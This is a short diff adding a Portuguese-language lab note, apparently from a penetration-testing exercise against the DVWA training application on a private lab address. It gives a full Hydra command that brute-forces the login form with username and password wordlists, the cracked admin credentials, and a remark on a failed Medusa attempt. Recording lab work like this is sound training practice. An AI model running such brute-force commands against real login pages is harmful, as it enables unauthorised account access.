@@ -1,0 +1,8 @@
+Comando executado (Hydra):
+hydra -L wordlists/usuarios.txt -P wordlists/senhas.txt 192.168.56.101 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" -t 4 -f -V
+
+Resultado obtido:
+[80][http-post-form] host: 192.168.56.101   login: admin   password: password
+
+Observação:
+Tentativa anterior com Medusa 2.3 (-M http) descartada por falso positivo (WARNING: Invalid method: POST). Acesso validado manualmente via navegador.
